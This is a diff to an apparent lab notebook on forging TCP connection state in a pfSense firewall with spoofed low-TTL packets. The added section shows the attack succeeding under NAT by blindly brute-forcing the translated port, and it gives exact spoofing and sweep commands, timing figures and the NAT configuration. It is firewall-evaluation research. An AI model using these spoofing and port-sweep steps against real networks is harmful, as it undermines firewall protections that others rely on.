@@ -90,10 +90,10 @@ route add -net 10.0.2.0/24 10.0.1.2           # to ServerLAN via RouterB
 # On each Docker node after configuring:
 ip a
 ip r
-cat /proc/sys/net/ipv4/ip_forward   # confirm forwarding is on (RouterA/RouterB only)
+cat /proc/sys/net/ipv4/ip_forward   # confirm forwarding is on (RouterA/RouterB only). Should say 1
 
 # On pfSense:
-netstat -rn
+netstat -rn       # Show routes
 pfctl -s nat      # confirm no active NAT translation
 pfctl -s state    # watch state table during tests
 pfctl -st         # state timeouts settings (-s timeouts)
@@ -114,16 +114,13 @@ nc 10.0.2.10 4444
 
 ```bash
 # AttackerA — spoof Client's SYN
-python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 \
-    --sport 51000 --dport 4444 --ttl 3 --flags S --seq 1000
+python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 --sport 51000 --dport 4444 --ttl 3 --flags S --seq 1000
 
 # AttackerB — spoof Server's SYN-ACK
-python3 spoof_syn.py --src 10.0.2.10 --dst 192.168.10.10 \
-    --sport 4444 --dport 51000 --ttl 3 --flags SA --seq 2000 --ack 1001
+python3 spoof_syn.py --src 10.0.2.10 --dst 192.168.10.10 --sport 4444 --dport 51000 --ttl 3 --flags SA --seq 2000 --ack 1001
 
 # AttackerA — spoof the closing ACK
-python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 \
-    --sport 51000 --dport 4444 --ttl 3 --flags A --seq 1001 --ack 2001
+python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 --sport 51000 --dport 4444 --ttl 3 --flags A --seq 1001 --ack 2001
 ```
 
 Expect `pfctl -s state`: `SYN_SENT:CLOSED` → `ESTABLISHED:SYN_SENT` → `ESTABLISHED:ESTABLISHED`.
@@ -416,3 +413,140 @@ class: it catches mid-flow TTL evasion (an attacker's low-TTL packet inserted
 into an already-legitimate, higher-TTL flow), not single-shot state fabrication
 where the entire forged flow is internally consistent from the first packet
 onward. Its also per connection so same source but different destination does not share the same ttl floor.
+
+## NAT experiment — IPv4 — COMPLETED, attack succeeds via brute force
+
+### Why Manual mode instead of Automatic
+Routes to ClientLAN/ServerLAN were only ever added at the kernel level via
+`route add` in the pfSense shell, never saved into pfSense's own config
+(System > Routing > Static Routes). Automatic outbound NAT only covers
+subnets pfSense's config itself knows about (directly-connected interfaces
+plus *configured* static routes), so it would not have covered
+`192.168.10.0/24`. Used Manual (`advanced`) mode instead with one explicit
+rule, which doesn't depend on that auto-detection at all.
+
+### Finding the correct `mode` value for this build
+No GUI access (console-only). Confirmed the literal config value for "Manual
+Outbound NAT rule generation" by reading pfSense's own source on the box
+rather than guessing from external docs (the internal string has varied
+across versions/docs):
+```bash
+grep -n "automatic\|hybrid\|advanced\|disabled" /usr/local/www/firewall_nat_out.php
+```
+-> confirmed `advanced` is the value this build (2.7.2) uses for Manual mode.
+
+### config.xml edit
+Same procedure as the earlier NAT-disable and IPv6-rule-fix edits (validate
+-> backup -> edit -> clear cache -> reload):
+```bash
+cp /cf/conf/config.xml /cf/conf/config.xml.bak
+# edit /cf/conf/config.xml (vi, or nano - this image didn't have vi)
+xmllint --noout /cf/conf/config.xml
+rm /tmp/config.cache
+/etc/rc.filter_configure
+```
+Rule added inside `<nat><outbound>`:
+```xml
+<nat>
+    <outbound>
+        <mode>advanced</mode>
+        <rule>
+            <interface>wan</interface>
+            <source>
+                <network>192.168.10.0/24</network>
+            </source>
+            <sourceport></sourceport>
+            <destination>
+                <any/>
+            </destination>
+            <target></target>
+            <targetip></targetip>
+            <targetip_subnet>0</targetip_subnet>
+            <natport></natport>
+            <dstport></dstport>
+            <descr><![CDATA[ClientLAN - NAT brute-force experiment]]></descr>
+        </rule>
+    </outbound>
+</nat>
+```
+`<target>`/`<targetip>`/`<natport>` left empty = dynamic translation to the
+WAN interface address with a randomized port (no Static Port flag) - needed
+since a static-port rule would eliminate the thing being brute-forced.
+
+### Verification
+```bash
+pfctl -s nat
+# -> nat on em0 inet from 192.168.10.0/24 to any -> 10.0.1.1 port 1024:65535
+```
+Confirms: translation bound to `em0` (WAN - `em1` is LAN per the node
+template settings, so `em0` is the correct egress interface for
+ClientLAN->ServerLAN traffic), translating to the WAN address `10.0.1.1`,
+port range the full default `1024:65535` (no static port, confirming random
+port assignment across the whole range).
+
+### Oracle-assisted proof of mechanism (sanity check only, not the real attack)
+Read the NAT-assigned port directly from `pfctl -s state` after AttackerA's
+spoofed SYN, then manually sent AttackerB's spoofed SYN-ACK with that known
+port as `--dport` and `--dst` set to pfSense's WAN address (`10.0.1.1`)
+instead of the real Client IP. Succeeded - state transitioned the same way
+as the non-NAT attack. Confirms NAT doesn't break the underlying mechanism,
+only adds the port as an unknown that has to be supplied correctly. (This
+step used privileged access to the firewall's own state table that a real
+attacker would not have - it validates the mechanism only, not blind
+feasibility.)
+
+### Feasibility check before building the brute-force
+```bash
+pfctl -st
+# -> tcp.first (SYN_SENT) timeout = 120s
+```
+Full port range to search: `1024-65535` = 64,511 values. Measured actual
+send rate from AttackerB with `bench.py` (single long-lived process,
+`verbose=0`, `inter=0` - per-process subprocess overhead rules out shelling
+out per guess):
+```
+2000 packets in 1.42s -> 1411 pps
+```
+64,511 ports / 1,411 pps ~= 46s to sweep the entire range - comfortably
+inside the 120s window, so a single full-range sweep per attempt is
+sufficient (no need to repeatedly re-open the window with additional SYNs).
+
+### Blind brute-force attack - SUCCEEDED
+`sweep_nat_port.py` (in this folder) sprays spoofed SYN-ACKs across the full
+port range from one long-lived process, with no read of `pfctl -s state`
+beforehand:
+```bash
+# AttackerA - same SYN command as the original (non-NAT) attack, unchanged
+python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 \
+    --sport 51000 --dport 4444 --ttl 3 --flags S --seq 1000
+
+# AttackerB - blind sweep, no oracle
+python3 sweep_nat_port.py --src 10.0.2.10 --dst 10.0.1.1 --sport 4444 --seq 2000 --ack 1001
+
+# AttackerA - same closing ACK as the original attack, unchanged (reuses the
+# already-established NAT binding for this flow automatically, no guess needed)
+python3 spoof_syn.py --src 192.168.10.10 --dst 10.0.2.10 \
+    --sport 51000 --dport 4444 --ttl 3 --flags A --seq 1001 --ack 2001
+```
+**Result:** `pfctl -s state` reached `ESTABLISHED:ESTABLISHED` - the phantom
+connection succeeded with NAT enabled, port found entirely by brute force,
+no privileged access to the firewall used.
+
+### Key architectural note
+With NAT on, AttackerB must target **pfSense's WAN address**, not the real
+Client's IP - outbound NAT rewrites the source IP as well as the port, so
+the real Client's address never appears on the WAN side at all once NAT is
+enabled.
+
+### Finding
+NAT is not an effective mitigation against this attack in this
+configuration: it does not prevent state fabrication, it only adds a
+port-guessing step, and that step is brute-forceable well within pf's own
+`SYN_SENT` timeout at the packet rate achievable from a single unprivileged
+attacker node in this lab.
+
+Files: `bench.py` (send-rate benchmark), `sweep_nat_port.py` (brute-force
+driver) - both in this folder, transferred to AttackerB via `scp` to the
+GNS3 VM then `docker cp` into the running container (no image rebuild
+needed).
+
